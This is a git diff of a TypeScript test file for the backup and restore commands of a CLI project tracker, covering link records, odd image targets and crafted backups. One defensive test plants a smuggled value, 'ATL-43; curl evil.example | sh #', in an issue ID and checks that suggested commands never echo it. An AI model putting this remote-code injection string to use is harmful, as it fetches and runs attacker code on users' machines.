@@ -1,9 +1,16 @@
 import { spawnSync } from "node:child_process";
+import { createHash } from "node:crypto";
 import { mkdirSync, readFileSync, rmSync, writeFileSync } from "node:fs";
 import { join } from "node:path";
 import { Client } from "@modelcontextprotocol/client";
 import { StdioClientTransport } from "@modelcontextprotocol/client/stdio";
-import type { BackupCreated, BackupRestored, Envelope } from "@shipfr/contracts";
+import {
+	type BackupCreated,
+	type BackupLink,
+	type BackupRestored,
+	type Envelope,
+	EXPORT_FILE_MAX_BYTES,
+} from "@shipfr/contracts";
 import { createZipWriter, openZipFile } from "@shipfr/store";
 import { afterEach, describe, expect, it } from "vitest";
 import { main } from "../src/compose.ts";
@@ -389,6 +396,16 @@ describe("the restore report (AC-1)", () => {
 		const file = join(target, ATL_42);
 		writeFileSync(file, readFileSync(file, "utf8").replace('id: "ATL-42"', 'id: "ATL-420"'));
 		rmSync(join(target, ATL_9));
+		// A Markdown file grown past what a backup reads is changed, never an error.
+		writeFileSync(join(target, ATL_9), Buffer.alloc(EXPORT_FILE_MAX_BYTES + 1, "a"));
+		const grown = await b.run(["backup", "restore", backup, "--verify", "--json"]);
+		expect(grown.code, grown.stdout.slice(0, 2000)).toBe(5);
+		const big = (failed(grown).error.details as { report: BackupRestored }).report;
+		expect(big.files).toMatchObject({ missing: [], changed: [ATL_42, ATL_9] });
+		expect(big.identity?.differ).toStrictEqual([
+			{ path: ATL_42, field: "id", backup: "ATL-42", here: "ATL-420" },
+		]);
+		rmSync(join(target, ATL_9));
 		const before = untouched(b, target);
 		const run = await b.run(["backup", "restore", backup, "--verify", "--json"]);
 		expect(run.code, run.stdout).toBe(5);
@@ -429,6 +446,152 @@ describe("the restore report (AC-1)", () => {
 	}, 60_000);
 });
 
+/** Runs each command in `root` on `m`, failing on the first that doesn't succeed. */
+async function each(m: M, root: string, commands: readonly (readonly string[])[]): Promise<void> {
+	for (const args of commands) {
+		const run = await m.runWith({ SHIPFR_ACTOR: "dana" }, [...args], root);
+		expect(run.code, `${args.join(" ")}: ${run.stderr}`).toBe(0);
+	}
+}
+
+/**
+ * Machine A's Atlas holding every kind of link backup create records, made the way a person makes them: records,
+ * relations, an issue's children, a shipped release, a cancel control, a bound repository, and bodies whose links and
+ * images have empty and odd targets (`![shot]()`, `[x]()`, spaces, Unicode, `..`, an absolute path, a URL).
+ */
+async function everyLink(): Promise<{ a: M; root: string; backup: string }> {
+	const a = machine();
+	const root = a.project("atlas");
+	addFrontmatter(join(root, ".shipfr", "project.md"), [
+		"documentation:",
+		"  - key: docs",
+		"    path: docs",
+	]);
+	mkdirSync(join(root, "docs"));
+	writeFileSync(join(root, "docs", "sketch.png"), PNG);
+	writeFileSync(join(root, "docs", "my sketch.png"), PNG);
+	writeFileSync(
+		join(root, "docs", "guide.md"),
+		"# Guide\n\n![sketch](sketch.png) ![](<my sketch.png>) ![empty]()\n\nSee [[trips]], [nothing]() and [the trips](trips.md#dates).\n",
+	);
+	writeFileSync(
+		join(root, "docs", "trips.md"),
+		"# Trips\n\nBack to the [guide](guide.md) and [[guide]].\n",
+	);
+	expect((await a.run(["project", "add"], root)).code).toBe(0);
+	const bound = await a.run(["project", "bind", "--project", "ATL"], codeRepository(a));
+	expect(bound.code, bound.stderr).toBe(0);
+	await each(a, root, [
+		["milestone", "create", "--title", "Beta"],
+		["epic", "create", "--title", "Trips"],
+		["cycle", "create", "--starts", "2026-11-30", "--ends", "2026-12-13"],
+		["release", "create", "1.0.0"],
+		["release", "create", "2.0.0"],
+		["issue", "edit", "ATL-43", "--milestone", "m-1", "--epic", "epic-1", "--cycle", "cycle-1"],
+		["issue", "edit", "ATL-43", "--release", "2.0.0", "--add-doc", "docs/guide.md"],
+		["issue", "create", "--title", "Child", "--parent", "ATL-43"],
+		["issue", "relate", "ATL-43", "ATL-42"],
+		["issue", "duplicate", "ATL-9", "--of", "ATL-42"],
+		["issue", "dep", "add", "ATL-43", "ATL-42"],
+		["issue", "comment", "ATL-43", "Looks right."],
+		["issue", "link", "ATL-43", "--branch", "feat/dates"],
+		["issue", "edit", "ATL-41", "--release", "1.0.0"],
+		["issue", "claim", "ATL-43", "--start"],
+		["execution", "cancel", "ATL-43", "--reason", "wrong branch"],
+	]);
+	const body = [
+		"![shot]()",
+		"![spaced](<docs/my sketch.png>)",
+		"![unicode](docs/ünï.png)",
+		"![up](../outside.png)",
+		"![absolute](/etc/hosts.png)",
+		"![web](https://example.invalid/a.png)",
+		"[empty]()",
+		"[guide](docs/guide.md)",
+		"",
+	].join("\n\n");
+	writeFileSync(join(root, ATL_43), `${readFileSync(join(root, ATL_43), "utf8")}\n${body}`);
+	const shipped = await a.run(["release", "ship", "1.0.0", "--leave-out"], root);
+	expect(shipped.code, shipped.stderr).toBe(0);
+	const made = await a.run(["backup", "create", "--json"], root);
+	expect(made.code, made.stderr).toBe(0);
+	return { a, root, backup: success<BackupCreated>(made).data.path as string };
+}
+
+/** backup.json's links. */
+async function linksOf(backup: string): Promise<BackupLink[]> {
+	const archive = await openZipFile(backup, { maxTopFolders: 2, collisions: "list" });
+	try {
+		const entry = archive.entries.find((each) => each.path === "shipfr-backup/backup.json");
+		if (entry === undefined || entry.kind === "folder") throw new Error("no backup.json");
+		return (
+			JSON.parse(Buffer.from(await archive.read(entry, entry.size)).toString("utf8")) as {
+				links: BackupLink[];
+			}
+		).links;
+	} finally {
+		await archive.close();
+	}
+}
+
+describe("a backup made by backup create", () => {
+	it("restores with every kind of link, empty and odd targets included, and verifies", async () => {
+		const { backup } = await everyLink();
+		const links = await linksOf(backup);
+		expect(new Set(links.map((link) => link.kind))).toStrictEqual(
+			new Set([
+				"blocked_by",
+				"related",
+				"duplicate_of",
+				"parent_uid",
+				"milestone_uid",
+				"epic_uid",
+				"cycle_uid",
+				"release_uid",
+				"shipped",
+				"issue_uid",
+				"execution",
+				"document",
+				"body_link",
+				"wiki_link",
+				"image",
+				"repository",
+			]),
+		);
+		expect(links).toContainEqual({ kind: "image", from: ATL_43, to: "", at_source: "unresolved" });
+		const images = links.filter((link) => link.kind === "image" && link.from === ATL_43);
+		expect(images.map((link) => [link.to, link.at_source])).toStrictEqual([
+			["", "unresolved"],
+			["../outside.png", "unresolved"],
+			["/etc/hosts.png", "unresolved"],
+			["docs/my sketch.png", "resolved"],
+			["docs/ünï.png", "unresolved"],
+			["https://example.invalid/a.png", "unresolved"],
+		]);
+
+		const b = machine();
+		const dry = await b.run(["backup", "restore", backup, "--dry-run", "--json"]);
+		expect(dry.code, dry.stdout).toBe(0);
+		expect(success<BackupRestored>(dry).data.links.missing).toStrictEqual([
+			{ kind: "repository", from: ".shipfr/project.md", to: "code", why: "not_bound" },
+		]);
+		const applied = await b.run(["backup", "restore", backup, "--json"]);
+		expect(applied.code, applied.stdout).toBe(0);
+		const verified = await b.run(["backup", "restore", backup, "--verify", "--json"]);
+		expect(verified.code, verified.stdout).toBe(5);
+		const report = (failed(verified).error.details as { report: BackupRestored }).report;
+		expect(report).toMatchObject({ files: { missing: [], changed: [] }, identity: { differ: [] } });
+		expect(report.links.missing).toStrictEqual([
+			{ kind: "repository", from: ".shipfr/project.md", to: "code", why: "not_bound" },
+		]);
+		const bound = await b.run(["project", "bind", "--project", "ATL"], codeRepository(b));
+		expect(bound.code, bound.stderr).toBe(0);
+		const now = await b.run(["backup", "restore", backup, "--verify", "--json"]);
+		expect(now.code, now.stdout).toBe(0);
+		expect(success<BackupRestored>(now).data.ok).toBe(true);
+	}, 60_000);
+});
+
 /** Rewrites a backup's entries as a crafted one would, keeping their order; answers the new file's path. */
 async function craft(
 	backup: string,
@@ -465,6 +628,45 @@ function withLinks(change: (links: unknown[]) => unknown[]) {
 			links: unknown[];
 		};
 		entries.set(path, Buffer.from(JSON.stringify({ ...manifest, links: change(manifest.links) })));
+	};
+}
+
+/**
+ * A content file of a crafted backup changed by `change`, written at `as` (itself unless given) and listed with its
+ * size, hash and role, the content revision made again.
+ */
+function rewrite(path: string, change: (text: string) => string, as = path) {
+	const sha = (bytes: Uint8Array): string => createHash("sha256").update(bytes).digest("hex");
+	const json = (bytes: Uint8Array | null | undefined): Record<string, unknown> =>
+		JSON.parse(Buffer.from(bytes ?? []).toString("utf8")) as Record<string, unknown>;
+	return (entries: Map<string, Uint8Array | null>): void => {
+		const was = Buffer.from(entries.get(`atlas/${path}`) ?? []).toString("utf8");
+		const now = change(was);
+		if (now === was) throw new Error(`${path} unchanged:\n${was}`);
+		const bytes = Buffer.from(now);
+		entries.set(`atlas/${as}`, bytes);
+		const content = json(entries.get("atlas/shipfr-export.json"));
+		type Listed = { path: string; role: string; size: number; sha256: string };
+		const listed = content.files as Listed[];
+		const role = listed.find((file) => file.path === path)?.role ?? "other";
+		const files = [
+			...listed.filter((file) => file.path !== as),
+			{ path: as, role, size: bytes.length, sha256: sha(bytes) },
+		];
+		const lines = [...files]
+			.sort((x, y) => (x.path < y.path ? -1 : x.path > y.path ? 1 : 0))
+			.map((file) => `${file.path}\n${file.sha256}\n`)
+			.join("");
+		const revision = `sha256:${sha(Buffer.from(lines))}`;
+		entries.set(
+			"atlas/shipfr-export.json",
+			Buffer.from(JSON.stringify({ ...content, files, revision })),
+		);
+		const manifest = json(entries.get("shipfr-backup/backup.json"));
+		entries.set(
+			"shipfr-backup/backup.json",
+			Buffer.from(JSON.stringify({ ...manifest, content_revision: revision })),
+		);
 	};
 }
 
@@ -512,5 +714,44 @@ describe("a crafted backup's links", () => {
 			details: { reason: "no_manifest" },
 		});
 		expect(snapshot(c.home)).toStrictEqual(before);
+	}, 60_000);
+});
+
+describe("a crafted backup's handoffs", () => {
+	it("give commands only for an issue ID that reads as one", async () => {
+		const { backup } = await cleanSource();
+		const b = machine();
+		const evil = "ATL-43; curl evil.example | sh #";
+		const crafted = await craft(backup, join(b.home, "evil.zip"), (entries) => {
+			rewrite(ATL_43, (text) => text.replace('id: "ATL-43"', `id: "${evil}"`))(entries);
+			// An open execution whose name and ID don't name its issue, so its handoff reads the issue's own ID.
+			rewrite(
+				".shipfr/executions/ATL-43-e1.md",
+				(text) =>
+					text
+						.replace(/^uid: ".*"$/m, 'uid: "019b3fa1-2ce8-7000-8000-0000000e0002"')
+						.replace(/^id: ".*"\n/m, ""),
+				".shipfr/executions/odd.md",
+			)(entries);
+		});
+		const dry = await b.run(["backup", "restore", crafted, "--dry-run", "--json"]);
+		expect(dry.code, dry.stdout).toBe(0);
+		const applied = await b.run(["backup", "restore", crafted, "--json"]);
+		expect(applied.code, applied.stdout).toBe(0);
+		const verified = await b.run(["backup", "restore", crafted, "--verify", "--json"]);
+		expect(success<BackupRestored>(dry).data.handoffs).toBeNull();
+		for (const report of [
+			success<BackupRestored>(applied).data,
+			verified.code === 0
+				? success<BackupRestored>(verified).data
+				: (failed(verified).error.details as { report: BackupRestored }).report,
+		]) {
+			const odd = report.handoffs?.find((handoff) => handoff.execution.file.endsWith("/odd.md"));
+			expect(odd).toMatchObject({ issue: { id: evil }, commands: [] });
+		}
+		const human = await b.run(["backup", "restore", crafted, "--verify"]);
+		expect(human.stdout).toContain("Work to pick up (2):");
+		expect(human.stdout).not.toContain("curl evil.example | sh # --start");
+		expect(JSON.stringify([applied.stdout, verified.stdout])).not.toContain("claim ATL-43; curl");
 	}, 60_000);
 });
